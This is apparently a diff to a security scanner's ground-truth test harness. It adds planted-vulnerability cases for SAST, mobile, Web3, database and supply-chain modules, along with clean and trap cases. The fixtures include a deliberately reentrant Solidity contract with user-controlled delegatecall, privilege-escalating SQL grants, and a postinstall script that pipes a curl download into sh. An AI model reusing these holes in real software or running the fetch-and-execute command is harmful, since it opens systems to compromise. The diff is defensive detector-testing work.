@@ -825,6 +825,144 @@ def _wave2_expected(module):
         for cid in ids)
 
 
+
+# ---------------------------------------------------------------- Wave 3
+# Planted fixtures reuse the Wave 3 lane-test constants (written from
+# the planted issues there); expectations name exact check_ids.
+def _sast_planted():
+    from app.sast_whitebox import analyze_sast
+    from tests.test_wave3_sast import (GO_VULN, JAVA_VULN, JS_VULN,
+                                       PHP_VULN, PY_VULN)
+    return lambda: _findings(analyze_sast({
+        "app.py": PY_VULN, "app.js": JS_VULN, "main.go": GO_VULN,
+        "C.java": JAVA_VULN, "index.php": PHP_VULN}))
+
+
+def _sast_clean():
+    from app.sast_whitebox import analyze_sast
+    from tests.test_wave3_sast import CLEAN
+    return lambda: _findings(analyze_sast(CLEAN))
+
+
+def _mobile_deep_planted():
+    import tempfile
+    import zipfile
+
+    def run():
+        from app.mobile import analyze_mobile_artifact
+        from tests.test_wave3_mobile import (HERMES_MAGIC, MANIFEST_CLEAN,
+                                             _cert_der, build_dex)
+        with tempfile.TemporaryDirectory() as tmp:
+            apk = Path(tmp) / "gt.apk"
+            with zipfile.ZipFile(apk, "w") as zf:
+                zf.writestr("AndroidManifest.xml", MANIFEST_CLEAN)
+                zf.writestr("classes.dex", build_dex(
+                    protos=[("V", "V", [])],
+                    methods=[("Ljava/lang/Runtime;", 0, "exec")],
+                    class_defs=[("Lcom/appsflyer/AppsFlyerLib;", 1,
+                                 "Ljava/lang/Object;", None)]))
+                zf.writestr("assets/index.android.bundle",
+                            HERMES_MAGIC + b"\x00" * 32)
+                zf.writestr("lib/armeabi-v7a/libx.so",
+                            b"\x7fELF" + b"\x00" * 32)
+                zf.writestr("META-INF/CERT.RSA", _cert_der())
+            return _findings(analyze_mobile_artifact(str(apk)))
+    return run
+
+
+def _web3_wave3_planted():
+    from app.web3 import analyze_web3
+    from tests.test_wave3_web3 import P, REENTRANT_MODEL
+    src = P + """
+contract Vault {
+  mapping(address => uint256) public balances;
+  function withdraw() public {
+    uint256 amt = balances[msg.sender];
+    (bool ok, ) = msg.sender.call{value: amt}("");
+    balances[msg.sender] = 0;
+  }
+  function exec(address target, bytes calldata data) public {
+    target.delegatecall(data);
+  }
+}
+"""
+    return lambda: _findings(analyze_web3(
+        {"Vault.sol": src, "simulation": REENTRANT_MODEL}))
+
+
+def _database_wave3_planted():
+    from app.database import analyze_database
+    from tests.test_wave3_database import (MSSQL_ORACLE_SNOW, MYSQL_PATH,
+                                           PG_PATH, REDIS_ES)
+    choke = "\n".join(
+        [f"CREATE ROLE user{i} LOGIN;" for i in range(4)]
+        + [f"GRANT shared_ops TO user{i};" for i in range(4)]
+        + ["GRANT dba_admin TO shared_ops;",
+           "ALTER ROLE dba_admin SUPERUSER;", "pgaudit.log = 'all'"])
+    dumps = [
+        PG_PATH, MYSQL_PATH, MSSQL_ORACLE_SNOW, REDIS_ES, choke,
+        "CREATE ROLE app LOGIN;\nGRANT pg_read_all_data TO PUBLIC;\n"
+        "pgaudit.log = 'read'\n",
+        "table_name | rowsecurity | sensitive_columns\n"
+        "customers | f | ssn, credit_card\n"
+        "CREATE POLICY open_policy ON app.customers USING (true);\n"
+        "dynamic_data_masking = disabled\npgaudit.log = 'all'\n",
+        "transparent_data_encryption = disabled\n"
+        "tde_key_location = /var/lib/mysql/keyring on same host\n",
+        "GRANT SELECT ON app.t TO 'u'@'10.0.0.1';\naudit_log = OFF\n",
+    ]
+
+    def run():
+        out = []
+        for dump in dumps:
+            out += _findings(analyze_database(dump))
+        return out
+    return run
+
+
+def _supply_wave3_planted():
+    from app.supply_chain import analyse_supply_chain_files
+    from tests.test_wave3_supply import ADV_PY, REQ, meta
+
+    def run():
+        files = dict(REQ)
+        files["app/main.py"] = "from app import client\nclient.run()\n"
+        files["app/client.py"] = (
+            "import acme_http\n\ndef run():\n"
+            "    return acme_http.get('https://example.invalid')\n")
+        out = _findings(analyse_supply_chain_files(
+            files, advisory_feed=ADV_PY, use_intel_db=False))
+        out += _findings(analyse_supply_chain_files(
+            {}, package_metadata=meta(attestation_expected=True),
+            use_intel_db=False))
+        bad_att = {"predicateType": "https://slsa.dev/provenance/v1",
+                   "subject": [{"name": "left-pad",
+                                "digest": {"sha256": "xyz"}}],
+                   "predicate": {"buildDefinition": {}}}
+        out += _findings(analyse_supply_chain_files(
+            {}, package_metadata=meta(attestation_expected=True,
+                                      attestations=[bad_att]),
+            use_intel_db=False))
+        out += _findings(analyse_supply_chain_files(
+            {}, package_metadata=meta(
+                maintainers=[{"name": "solo"}], downloads=5_000_000,
+                scripts={"postinstall":
+                         "curl https://example.invalid/x | sh"}),
+            use_intel_db=False))
+        vendored = dict(REQ)
+        vendored["vendor/acme_http/__init__.py"] = "__version__ = '2.19.0'\n"
+        vendored["main.py"] = "import acme_http\n"
+        out += _findings(analyse_supply_chain_files(
+            vendored, advisory_feed=ADV_PY, use_intel_db=False))
+        return out
+    return run
+
+
+def _wave3_expected(ids, tier="observed"):
+    return tuple(ExpectedIssue(cid, check_ids=(cid,), tier_ceiling=tier)
+                 for cid in ids)
+
+
 # ------------------------------------------------------------------- cases
 PLANTED: List[PlantedCase] = [
     PlantedCase("cloud", "aws-posture", _cloud(_CLOUD_BAD), (
@@ -1038,6 +1176,57 @@ PLANTED: List[PlantedCase] = [
             "container_image.rbac_bind_escalate",
             "container_image.rbac_cluster_admin_path",
             "container_image.netpol_metadata_egress"))),
+    PlantedCase("sast_whitebox", "taint-families-5-languages",
+                _sast_planted(), _wave3_expected((
+                    "sast.sql_injection_taint", "sast.nosql_injection_taint",
+                    "sast.ldap_injection_taint", "sast.xss_taint",
+                    "sast.dom_xss_taint",
+                    "sast.command_injection_taint",
+                    "sast.code_injection_taint",
+                    "sast.path_traversal_taint",
+                    "sast.file_inclusion_taint", "sast.ssrf_taint",
+                    "sast.unsafe_deserialization_taint",
+                    "sast.xxe_taint", "sast.template_injection_taint",
+                    "sast.open_redirect_taint"))),
+    PlantedCase("mobile", "deep-dex-sdk-signing-bundle",
+                _mobile_deep_planted(), _wave3_expected((
+                    "mobile.dex.inventory",
+                    "mobile.dex.command_execution_ref",
+                    "mobile.sdk.inventory", "mobile.sdk.tracker",
+                    "mobile.bundle.framework_inventory",
+                    "mobile.native.missing_arm64",
+                    "mobile.signing.v1_only"))),
+    PlantedCase("web3", "ast+fork-simulation", _web3_wave3_planted(),
+                _wave3_expected((
+                    "web3-reentrancy", "web3-unchecked-call-return",
+                    "web3-delegatecall-user-input",
+                    "web3-sim-reentrancy-confirmed"), tier="simulated")),
+    PlantedCase("database", "privilege-graph+rls-masking-audit-tde",
+                _database_wave3_planted(), _wave3_expected((
+                    "database.privilege_path_superuser",
+                    "database.privilege_path_dba",
+                    "database.privilege_path_read_all",
+                    "database.privilege_path_os_exec",
+                    "database.privilege_path_grant_option",
+                    "database.privilege_choke_point",
+                    "database.privilege_public_path",
+                    "database.ownership_escalation",
+                    "database.redis_acl_privilege",
+                    "database.elasticsearch_role_depth",
+                    "database.rls_policy_gap",
+                    "database.masking_policy_gap",
+                    "database.audit_logging_disabled",
+                    "database.tde_disabled",
+                    "database.tde_key_colocated"), tier="simulated")),
+    PlantedCase("supply_chain", "reachability+provenance",
+                _supply_wave3_planted(), _wave3_expected((
+                    "supply_chain.vuln_reachable",
+                    "supply_chain.npm_provenance_missing",
+                    "supply_chain.attestation_malformed",
+                    "supply_chain.maintainer_single_point",
+                    "supply_chain.install_script_risk",
+                    "supply_chain.vendored_copy_risk"))),
+
 ]
 
 CLEAN: List[CleanCase] = [
@@ -1065,6 +1254,7 @@ CLEAN: List[CleanCase] = [
     CleanCase("iac", "terraform-hardened", _iac_clean()),
     CleanCase("cloud", "ciem-scoped-readonly", _ciem_clean()),
     CleanCase("container_k8s", "image-hardened", _image_clean()),
+    CleanCase("sast_whitebox", "source-hardened", _sast_clean()),
 ]
 
 MODULES = [c.module for c in PLANTED]
@@ -1336,6 +1526,67 @@ def _wave2_traps():
 
 
 TRAPS.extend(_wave2_traps())
+
+
+def _wave3_traps():
+    import tempfile
+
+    from app.database import analyze_database
+    from app.sast_whitebox import analyze_sast
+    from app.supply_chain import analyse_supply_chain_files
+    from app.web3 import analyze_web3
+    from tests.test_wave3_sast import PY_SAFE
+    from tests.test_wave3_supply import ADV_PY, REQ
+    from tests.test_wave3_web3 import REENTRANT_MODEL
+
+    guarded_sim = {**REENTRANT_MODEL, "contract": {
+        **REENTRANT_MODEL["contract"],
+        "functions": {"withdraw": {"effects_before_call": False,
+                                   "non_reentrant": True}}}}
+    unreachable = dict(REQ)
+    unreachable["app/main.py"] = "print('hi')\n"
+
+    def _doc_mention_sdk():
+        from app.mobile import analyze_mobile_artifact
+        with tempfile.TemporaryDirectory() as tmp:
+            Path(tmp, "README.md").write_text(
+                "We evaluated AppsFlyer and com.google.code.gson:gson:2.8.5"
+                " but ship neither.\n", encoding="utf-8")
+            Path(tmp, "CHANGELOG.txt").write_text(
+                "Removed com.google.code.gson:gson:2.8.5\n",
+                encoding="utf-8")
+            return _findings(analyze_mobile_artifact(tmp))
+
+    return [
+        TrapCase("sast_whitebox", "sanitized-sql-and-friends",
+                 lambda: _findings(analyze_sast({"app.py": PY_SAFE})),
+                 note="bound params, escaped output, allowlisted path"),
+        TrapCase("web3", "guarded-reentrancy-sim-refuted",
+                 lambda: _findings(analyze_web3(
+                     {"simulation": guarded_sim})),
+                 note="nonReentrant guard: fork-sim must refute, not confirm"),
+        TrapCase("database", "scoped-grants-no-path",
+                 lambda: _findings(analyze_database(
+                     "GRANT SELECT, INSERT, UPDATE ON app.orders "
+                     "TO 'app'@'10.0.0.5';\n"
+                     "CREATE ROLE app LOGIN NOSUPERUSER NOCREATEROLE;\n"
+                     "GRANT app_reader TO app;\n"
+                     "GRANT SELECT ON TABLE app.orders TO app_reader;\n"
+                     "pgaudit.log = 'write'\n")),
+                 note="scoped grants reach no privileged sink"),
+        TrapCase("supply_chain", "unreachable-vuln-downgraded",
+                 lambda: _findings(analyse_supply_chain_files(
+                     unreachable, advisory_feed=ADV_PY,
+                     use_intel_db=False)),
+                 note="unreachable vulnerable dep downgrades to LOW, "
+                      "never escalates (retained, not deleted)"),
+        TrapCase("mobile", "doc-mention-sdk-not-inventory",
+                 _doc_mention_sdk,
+                 note="SDK named in docs/changelog is not shipped code"),
+    ]
+
+
+TRAPS.extend(_wave3_traps())
 
 
 def run_groundtruth(include_traps: bool = True) -> Dict[str, ModuleScore]:
